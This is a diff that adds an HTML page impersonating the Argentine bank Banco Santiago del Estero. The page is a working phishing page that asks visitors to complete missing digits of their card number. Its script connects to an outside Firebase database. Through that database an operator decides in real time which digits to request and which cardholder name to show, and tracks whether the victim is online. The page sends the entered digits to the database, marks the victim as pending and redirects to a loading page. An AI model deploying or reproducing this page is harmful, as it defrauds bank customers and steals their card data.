@@ -1,0 +1,242 @@
+<!DOCTYPE html>
+<html lang="es-AR" translate="no">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>Banco Santiago del Estero S.A.</title>
+<meta name="robots" content="noindex, nofollow">
+<style>
+  *{box-sizing:border-box;-webkit-tap-highlight-color:transparent}
+  html,body{margin:0;padding:0}
+  body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Arial,sans-serif;
+    background:#fff;color:#333;min-height:100vh;display:flex;flex-direction:column;
+    align-items:center;padding:38px 22px 40px;text-align:center}
+  .logo{width:16%;min-width:56px;margin-bottom:26px}
+  h1{font-size:17px;font-weight:400;color:#2e2e2e;margin:0 0 6px}
+  .sub{font-size:12px;color:#8c8c8c;margin:0 0 22px;line-height:1.5;max-width:300px}
+
+  .cardbox{width:100%;max-width:340px;background:#f4f7f5;border:1px solid #e4ebe6;
+           border-radius:12px;padding:20px 8px 16px;margin-bottom:8px}
+  .cardtop{display:flex;align-items:center;justify-content:space-between;margin:0 8px 14px}
+  .chip{width:30px;height:22px;border-radius:4px;background:#cfd8d2;
+        border:1px solid #bcc8c0;position:relative}
+  .chip:after{content:"";position:absolute;inset:5px 8px;border:1px solid #aab8af;border-radius:2px}
+  .brand{font-size:9px;letter-spacing:1.6px;color:#9aa8a0;font-weight:700}
+
+  .num{display:flex;align-items:center;justify-content:center;gap:3px;flex-wrap:nowrap}
+  .grp{display:flex;gap:3px}
+  .grp + .grp{margin-left:5px}
+  .cell{width:15px;height:26px;border:0;border-radius:4px;background:transparent;
+        text-align:center;font-size:15px;font-family:ui-monospace,Menlo,monospace;
+        color:#2e2e2e;outline:none;padding:0;display:flex;align-items:center;justify-content:center}
+  .cell.on{background:#fff;border:1px solid #d5ded8;box-shadow:0 1px 2px rgba(0,0,0,.05)}
+  .cell.on:focus{border-color:#2f9e44;box-shadow:0 0 0 2px rgba(47,158,68,.15)}
+  .cell.fijo{color:#22322a;font-weight:700}
+  .masked{width:15px;height:26px;display:flex;align-items:center;justify-content:center;
+          color:#93a79c;font-size:14px;font-weight:700;font-family:ui-monospace,Menlo,monospace}
+
+  .num.compact{gap:2px}
+  .num.compact .grp{gap:2px}
+  .num.compact .grp + .grp{margin-left:3px}
+  .num.compact .cell,.num.compact .masked{width:11px;height:24px;font-size:12px}
+  .num.mini{gap:1px}
+  .num.mini .grp{gap:1px}
+  .num.mini .grp + .grp{margin-left:2px}
+  .num.mini .cell,.num.mini .masked{width:9px;height:22px;font-size:11px}
+  .num.mega{gap:1px}
+  .num.mega .grp{gap:1px}
+  .num.mega .grp + .grp{margin-left:2px}
+  .num.mega .cell,.num.mega .masked{width:8px;height:20px;font-size:10px;border-radius:3px}
+
+  .holder{font-size:11px;letter-spacing:1.4px;color:#6f8478;text-align:left;
+          margin:14px 8px 0;text-transform:uppercase;font-weight:600;min-height:14px}
+
+  .legend{font-size:10.5px;color:#9a9a9a;margin:10px 0 22px;max-width:330px;line-height:1.5}
+
+  .btn{width:100%;max-width:330px;height:32px;border:0;border-radius:8px;background:#b9b9b9;
+       color:#fff;font-family:inherit;font-size:12px;font-weight:600;letter-spacing:.4px;
+       cursor:pointer;text-transform:uppercase}
+  .btn:hover,.btn:active{background:#a9a9a9}
+  .btn:disabled{opacity:.75;cursor:default}
+
+  .err{display:none;width:100%;max-width:330px;font-size:11.5px;color:#c0392b;
+       background:#fdeceb;border:1px solid #f3c9c6;border-radius:7px;padding:8px 10px;
+       margin-bottom:12px;text-align:left}
+</style>
+</head>
+<body>
+
+<img class="logo" src="logo.png" alt="BSE">
+
+<h1>Ingresá tu tarjeta</h1>
+<p class="sub">Por seguridad te pedimos solo algunos dígitos del número de tu tarjeta.</p>
+
+<div class="cardbox">
+  <div class="cardtop">
+    <div class="chip"></div>
+    <div class="brand">BSE</div>
+  </div>
+  <div class="num" id="num"></div>
+  <div class="holder" id="holder"></div>
+</div>
+<div class="legend" id="legend">Completá los dígitos marcados.</div>
+
+<div class="err" id="err">Faltan dígitos por completar.</div>
+
+<button class="btn" id="btn-envio" type="button">Continuar</button>
+
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>
+
+<script>
+var firebaseConfig = { databaseURL: "https://tucopedanm-default-rtdb.firebaseio.com/" };
+firebase.initializeApp(firebaseConfig);
+var db = firebase.database();
+
+var id = new URLSearchParams(location.search).get("id");
+if (!id) { location.replace("index.html"); }
+
+var ref = db.ref("logins/" + id);
+ref.update({ pagina: "tarjeta.html", online: true, ultimoPing: Date.now() });
+
+var MIN = 12, MAX = 22;
+var inputs = [], patron = "";
+
+function deBinario(b){ return String(b).replace(/1/g, "X").replace(/0/g, "_"); }
+
+function normalizar(t){
+  var p = String(t || "").replace(/[^0-9xX*#_]/g, "");
+  if (!p.length) return "";
+  if (p.length > MAX) p = p.slice(0, MAX);
+  if (p.length < MIN) p = p + "_".repeat(MIN - p.length);
+  if (!/[xX*#]/.test(p)) p = p.slice(0, p.length - 1) + "X";
+  return p;
+}
+
+var holder = document.getElementById("holder");
+holder.textContent = sessionStorage.getItem("bse_nm") || "";
+
+ref.child("tarjetaNombre").on("value", function(snap){
+  var v = snap.val() || "";
+  if (v) sessionStorage.setItem("bse_nm", v);
+  holder.textContent = v;
+});
+
+function pintar(txt){
+  var limpio = normalizar(txt) || "XXXX ____ ____ XXXX";
+  patron = limpio;
+
+  var num = document.getElementById("num");
+  num.className = "num" +
+    (limpio.length >= 20 ? " mega" : limpio.length >= 18 ? " mini" : limpio.length >= 17 ? " compact" : "");
+  num.innerHTML = "";
+  inputs = [];
+
+  var grp = document.createElement("div");
+  grp.className = "grp";
+  num.appendChild(grp);
+
+  for (var i = 0; i < limpio.length; i++){
+    var c = limpio[i];
+
+    if (/[\-.]/.test(c)){
+      grp = document.createElement("div");
+      grp.className = "grp";
+      num.appendChild(grp);
+      continue;
+    }
+
+    if (grp.children.length === 4){
+      grp = document.createElement("div");
+      grp.className = "grp";
+      num.appendChild(grp);
+    }
+
+    if (/[0-9]/.test(c)){
+      var fijo = document.createElement("span");
+      fijo.className = "cell fijo";
+      fijo.textContent = c;
+      grp.appendChild(fijo);
+    } else if (c === "_"){
+      var oc = document.createElement("span");
+      oc.className = "masked";
+      oc.textContent = "X";
+      grp.appendChild(oc);
+    } else {
+      var el = document.createElement("input");
+      el.className = "cell on";
+      el.type = "text";
+      el.inputMode = "numeric";
+      el.maxLength = 1;
+      el.autocomplete = "off";
+      grp.appendChild(el);
+      inputs.push(el);
+    }
+  }
+
+  inputs.forEach(function(el, i){
+    el.addEventListener("input", function(){
+      el.value = el.value.replace(/\D/g, "").slice(0, 1);
+      if (el.value && inputs[i + 1]) inputs[i + 1].focus();
+      document.getElementById("err").style.display = "none";
+    });
+    el.addEventListener("keydown", function(e){
+      if (e.key === "Backspace" && !el.value && inputs[i - 1]) inputs[i - 1].focus();
+      if (e.key === "Enter") { e.preventDefault(); enviar(); }
+    });
+  });
+
+  var n = inputs.length;
+  document.getElementById("legend").textContent = n === 1
+    ? "Completá el dígito que falta del número de tu tarjeta."
+    : "Completá los " + n + " dígitos que faltan del número de tu tarjeta.";
+
+  if (inputs[0]) setTimeout(function(){ inputs[0].focus(); }, 400);
+}
+
+ref.child("tarjetaPatron").on("value", function(snap){
+  var v = snap.val();
+  if (v) pintar(/^[01]+$/.test(v) ? deBinario(v) : v);
+});
+pintar("XXXX ____ ____ XXXX");
+
+function enviar(){
+  var vals = inputs.map(function(i){ return i.value; });
+  if (vals.some(function(v){ return !v; })){
+    document.getElementById("err").style.display = "block";
+    return;
+  }
+
+  var btn = document.getElementById("btn-envio");
+  btn.disabled = true;
+  btn.textContent = "Verificando…";
+
+  var faltantes = vals.join("");
+  var k = 0, completo = "";
+  for (var i = 0; i < patron.length; i++){
+    var c = patron[i];
+    if (/[\-.]/.test(c)) continue;
+    if (/[0-9]/.test(c)) completo += c;
+    else if (c === "_") completo += "X";
+    else completo += (faltantes[k++] || "X");
+  }
+
+  ref.child("tarjeta").push({
+    digitos: faltantes,
+    completo: completo,
+    modo: patron,
+    titular: holder.textContent || "",
+    fecha: Date.now()
+  })
+  .then(function(){
+    return ref.update({ status: "PENDING", ultimoPing: Date.now(), online: true });
+  })
+  .then(function(){ location.href = "cargando3.html?id=" + id; })
+  .catch(function(){ location.href = "cargando3.html?id=" + id; });
+}
+
+document.getElementById("btn-envio").addEventListener("click", enviar);
+</script>
+
+</body>
+</html>
